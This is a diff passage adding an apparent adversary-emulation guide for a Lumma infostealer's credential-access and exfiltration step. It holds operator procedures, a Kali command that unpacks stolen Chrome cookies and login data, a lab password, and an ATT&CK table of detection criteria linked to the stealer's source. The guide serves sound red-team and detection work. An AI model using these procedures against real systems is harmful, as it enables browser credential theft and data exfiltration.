1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.trellix.com/blogs/research/a-deep-dive-into-the-latest-version-of-lumma-infostealer/" class="outbound" target="_blank"><span>5</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+<h2 id="step-2---credential-access--exfiltration">Step 2 - Credential Access &amp; Exfiltration</h2>
+<h3 id="voice-track-1">Voice Track</h3>
+<p>After the anti-sandbox check passes, the infostealer connects to its C2 server
+at <code translate="no" v-pre>https://nedrysprogrammerguide.com/api</code> to retrieve its configuration file
+and then proceeds to collect files of interest, Chrome browser credentials, and
+other Chrome data. Collected files are compressed into zip archives and
+exfiltrated via HTTPS POST requests to the C2 server.</p>
+<h3 id="procedures-2">Procedures</h3>
+<ul>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Wait for the infostealer to perform its tasks. In the Kali C2 server output
+for the Lumma handler, confirm that the collected files and browser data
+zip archives (<code translate="no" v-pre>Chrome.zip</code> and <code translate="no" v-pre>ImportantFiles_Desktop.zip</code>) are successfully
+exfiltrated.</p>
+</li>
+<li>
+<p><span class="docs-emoji">&#x1F4F8;</span> Screenshot the following items:</p>
+<ul>
+<li><span class="docs-emoji">&#x1F4D5;</span> Adversary output</li>
+</ul>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Open a new bash terminal tab in Kali and run the following commands to verify
+that the browser files were successfully exfiltrated. Ensure <code translate="no" v-pre>Cookies</code>,
+<code translate="no" v-pre>History</code>, <code translate="no" v-pre>Login Data</code>, and <code translate="no" v-pre>db.bin</code> are included in the output.</p>
+<retype-table copy-text="| Password
+  |  -
+  | Atrocious-Cathedral">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Atrocious-Cathedral</td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">cd /opt/kalidev/clickfix_qilin/Resources/controlServer/files
+sudo unzip Chrome.zip -d chrome
+ls -al chrome/</code></pre>
+</doc-codeblock></div>
+</li>
+</ul>
+<h3 id="reference-tables-1">Reference Tables</h3>
+<retype-table copy-text="| Tactic | Technique ID | Technique Name | Platform | Detection Criteria | Category | Stage | Red Team Activity | Hosts | Users | Source Code Links | Relevant CTI Reports
+|  - | - | - | - | - | - | - | - | - | - | - | -
+| Command and Control | T1071.001 | Application Layer Protocol: Web Protocols | Windows | `limusaurus_evolved.exe` resolves `https://nedrysprogrammerguide.com/api` and sends an HTTPS POST request to `27.45.54.133:443`. | High | Mid | Lumma downloads configuration file over HTTPS from `https://nedrysprogrammerguide.com/api`. | spino (10.23.4.102) | asidhu | [PerformHttpPost](../Resources/lumma/stealer/src/comms.cpp#L20-L167) | [1], [2], [4], [5]
+| Command and Control | T1573.002 | Encrypted Channel: Asymmetric Cryptography | Windows | `limusaurus_evolved.exe` communicates with `nedrysprogrammerguide.com` (`27.45.54.133:443`) over HTTPS | Medium | Mid | Lumma communicates with `https://nedrysprogrammerguide.com/api` over HTTPS. | spino (10.23.4.102) | asidhu | [PerformHttpPost](../Resources/lumma/stealer/src/comms.cpp#L46) | [1], [2]
+| Defense Evasion | T1140 | Deobfuscate/Decode Files or Information | Windows | `limusaurus_evolved.exe` base64-decodes downloaded configuration. | Medium | Mid | Lumma base64-decodes configuration | spino (10.23.4.102) | asidhu | [FetchConfig](../Resources/lumma/stealer/src/config.cpp#L497-L505), [PI_Base64DecodeInPlace](../Resources/lumma/stealer/src/pi_base64.cpp#L82-L163) | [3], [6]
+| Defense Evasion | T1140 | Deobfuscate/Decode Files or Information | Windows | `limusaurus_evolved.exe` XOR-decrypts downloaded configuration. | Medium | Mid | Lumma XOR-decrypts configuration | spino (10.23.4.102) | asidhu | [FetchConfig](../Resources/lumma/stealer/src/config.cpp#L507-L513), [XorInPlace](../Resources/lumma/stealer/src/xor.cpp#L7-L26) | [3], [6]
+| Discovery | T1083 | File and Directory Discovery | Windows | `limusaurus_evolved.exe` iterates over various directories to search for files of interest | Low | Mid | Lumma iterates over various directories to search for files of interest | spino (10.23.4.102) | asidhu | [SearchAndCollect](../Resources/lumma/stealer/src/stealer.cpp#L40-L300), [PerformCollection](../Resources/lumma/stealer/src/stealer.cpp#L929-L1013) | [2], [5]
+| Collection | T1119 | Automated Collection | Windows | `limusaurus_evolved.exe` iterates over various directories to collect files of interest | High | Mid | Lumma iterates over various directories to collect files of interest | spino (10.23.4.102) | asidhu | [SearchAndCollect](../Resources/lumma/stealer/src/stealer.cpp#L40-L300), [PerformCollection](../Resources/lumma/stealer/src/stealer.cpp#L929-L1013) | [2], [5], [6]
+| Collection | T1005 | Data from Local System | Windows | `limusaurus_evolved.exe` iterates over various directories to collect files of interest | High | Mid | Lumma iterates over various directories to collect files of interest | spino (10.23.4.102) | asidhu | [SearchAndCollect](../Resources/lumma/stealer/src/stealer.cpp#L40-L300), [PerformCollection](../Resources/lumma/stealer/src/stealer.cpp#L929-L1013) | [2], [5], [6]
+| Credential Access | T1552.001 | Unsecured Credentials: Credentials In Files | Windows | `limusaurus_evolved.exe` searches for files in `%userprofile%` whose names contain words like `pass`, `ledger`, or `wallet` | Critical | Late | Lumma searches for files in `%userprofile%` whose names contain words like `pass`, `ledger`, or `wallet` | spino (10.23.4.102) | asidhu | [SearchAndCollect](../Resources/lumma/stealer/src/stealer.cpp#L40-L300), [Infostealer Config](../Resources/controlServer/handlers/lumma/configs/muldoonlives.json#L262-L278) | [2], [5], [6]
+| Credential Access | T1555.003 | Credentials from Password Stores: Credentials from Web Browsers | Windows | `limusaurus_evolved.exe` collects the `Login Data` file from the user's Chrome directory | Critical | Late | Lumma collects Chrome credential file. | spino (10.23.4.102) | asidhu | [StealFromChromeBasedBrowser](../Resources/lumma/stealer/src/stealer.cpp#L861-L927) | [2], [4], [5], [6]
+| Credential Access | T1539 | Steal Web Session Cookie | Windows | `limusaurus_evolved.exe` collects the `Cookies` file from the user's Chrome directory | Critical | Late | Lumma collects the Chrome cookies database file | spino (10.23.4.102) | asidhu | [StealFromChromeBasedBrowser](../Resources/lumma/stealer/src/stealer.cpp#L861-L927) | [2], [4], [5], [6]">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Tactic</th>
+<th>Technique ID</th>
+<th>Technique Name</th>
+<th>Platform</th>
+<th>Detection Criteria</th>
+<th>Category</th>
+<th>Stage</th>
+<th>Red Team Activity</th>
+<th>Hosts</th>
+<th>Users</th>
+<th>Source Code Links</th>
+<th>Relevant CTI Reports</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Command and Control</td>
+<td>T1071.001</td>
+<td>Application Layer Protocol: Web Protocols</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>limusaurus_evolved.exe</code> resolves <code translate="no" v-pre>https://nedrysprogrammerguide.com/api</code> and sends an HTTPS POST request to <code translate="no" v-pre>27.45.54.133:443</code>.</td>
+<td>High</td>
+<td>Mid</td>
+<td>Lumma downloads configuration file over HTTPS from <code translate="no" v-pre>https://nedrysprogrammerguide.com/api</code>.</td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td><a href="../../resources/lumma/stealer/src/comms.cpp#L20-L167">PerformHttpPost</a></td>
+<td><a href="https://www.fortinet.com/blog/threat-research/lumma-variant-on-youtube" class="outbound" target="_blank"><span>1</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.microsoft.com/en-us/security/blog/2025/05/21/lumma-stealer-breaking-down-the-delivery-techniques-and-capabilities-of-a-prolific-infostealer/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://securityscorecard.com/wp-content/uploads/2024/01/Whitepaper-Revisiting-Heavens-Gate-With-Lumma-Stealer.pdf" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.trellix.com/blogs/research/a-deep-dive-into-the-latest-version-of-lumma-infostealer/" class="outbound" target="_blank"><span>5</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Command and Control</td>
+<td>T1573.002</td>
+<td>Encrypted Channel: Asymmetric Cryptography</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>limusaurus_evolved.exe</code> communicates with <code translate="no" v-pre>nedrysprogrammerguide.com</code> (<code translate="no" v-pre>27.45.54.133:443</code>) over HTTPS</td>
+<td>Medium</td>
+<td>Mid</td>
+<td>Lumma communicates with <code translate="no" v-pre>https://nedrysprogrammerguide.com/api</code> over HTTPS.</td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td><a href="../../resources/lumma/stealer/src/comms.cpp#L46">PerformHttpPost</a></td>
+<td><a href="https://www.fortinet.com/blog/threat-research/lumma-variant-on-youtube" class="outbound" target="_blank"><span>1</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.microsoft.com/en-us/security/blog/2025/05/21/lumma-stealer-breaking-down-the-delivery-techniques-and-capabilities-of-a-prolific-infostealer/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Defense Evasion</td>
+<td>T1140</td>
+<td>Deobfuscate/Decode Files or Information</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>limusaurus_evolved.exe</code> base64-decodes downloaded configuration.</td>
+<td>Medium</td>
+<td>Mid</td>
+<td>Lumma base64-decodes configuration</td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td><a href="../../resources/lumma/stealer/src/config.cpp#L497-L505">FetchConfig</a>, <a href="../../resources/lumma/stealer/src/pi_base64.cpp#L82-L163">PI_Base64DecodeInPlace</a></td>
+<td><a href="https://outpost24.com/blog/lummac2-anti-sandbox-technique-trigonometry-human-detection/" class="outbound" target="_blank"><span>3</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.welivesecurity.com/en/eset-research/eset-takes-part-global-operation-disrupt-lumma-stealer/" class="outbound" target="_blank"><span>6</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Defense Evasion</td>
+<td>T1140</td>
+<td>Deobfuscate/Decode Files or Information</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>limusaurus_evolved.exe</code> XOR-decrypts downloaded configuration.</td>
+<td>Medium</td>
+<td>Mid</td>
+<td>Lumma XOR-decrypts configuration</td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td><a href="../../resources/lumma/stealer/src/config.cpp#L507-L513">FetchConfig</a>, <a href="../../resources/lumma/stealer/src/xor.cpp#L7-L26">XorInPlace</a></td>
+<td><a href="https://outpost24.com/blog/lummac2-anti-sandbox-technique-trigonometry-human-detection/" class="outbound" target="_blank"><span>3</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.welivesecurity.com/en/eset-research/eset-takes-part-global-operation-disrupt-lumma-stealer/" class="outbound" target="_blank"><span>6</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Discovery</td>
+<td>T1083</td>
+<td>File and Directory Discovery</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>limusaurus_evolved.exe</code> iterates over various directories to search for files of interest</td>
+<td>Low</td>
+<td>Mid</td>
+<td>Lumma iterates over various directories to search for files of interest</td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td><a href="../../resources/lumma/stealer/src/stealer.cpp#L40-L300">SearchAndCollect</a>, <a href="../../resources/lumma/stealer/src/stealer.cpp#L929-L1013">PerformCollection</a></td>
+<td><a href="https://www.microsoft.com/en-us/security/blog/2025/05/21/lumma-stealer-breaking-down-the-delivery-techniques-and-capabilities-of-a-prolific-infostealer/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.trellix.com/blogs/research/a-deep-dive-into-the-latest-version-of-lumma-infostealer/" class="outbound" target="_blank"><span>5</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Collection</td>
+<td>T1119</td>
+<td>Automated Collection</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>limusaurus_evolved.exe</code> iterates over various directories to collect files of interest</td>
+<td>High</td>
+<td>Mid</td>
+<td>Lumma iterates over various directories to collect files of interest</td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td><a href="../../resources/lumma/stealer/src/stealer.cpp#L40-L300">SearchAndCollect</a>, <a href="../../resources/lumma/stealer/src/stealer.cpp#L929-L1013">PerformCollection</a></td>
+<td><a href="https://www.microsoft.com/en-us/security/blog/2025/05/21/lumma-stealer-breaking-down-the-delivery-techniques-and-capabilities-of-a-prolific-infostealer/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.trellix.com/blogs/research/a-deep-dive-into-the-latest-version-of-lumma-infostealer/" class="outbound" target="_blank"><span>5</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.welivesecurity.com/en/eset-research/eset-takes-part-global-operation-disrupt-lumma-stealer/" class="outbound" target="_blank"><span>6</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Collection</td>
+<td>T1005</td>
+<td>Data from Local System</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>limusaurus_evolved.exe</code> iterates over various directories to collect files of interest</td>
+<td>High</td>
+<td>Mid</td>
+<td>Lumma iterates over various directories to collect files of interest</td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td><a href="../../resources/lumma/stealer/src/stealer.cpp#L40-L300">SearchAndCollect</a>, <a href="../../resources/lumma/stealer/src/stealer.cpp#L929-L1013">PerformCollection</a></td>
+<td><a href="https://www.microsoft.com/en-us/security/blog/2025/05/21/lumma-stealer-breaking-down-the-delivery-techniques-and-capabilities-of-a-prolific-infostealer/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.trellix.com/blogs/research/a-deep-dive-into-the-latest-version-of-lumma-infostealer/" class="outbound" target="_blank"><span>5</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.welivesecurity.com/en/eset-research/eset-takes-part-global-operation-disrupt-lumma-stealer/" class="outbound" target="_blank"><span>6</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Credential Access</td>
+<td>T1552.001</td>
+<td>Unsecured Credentials: Credentials In Files</td>
+<td>Windows</td>
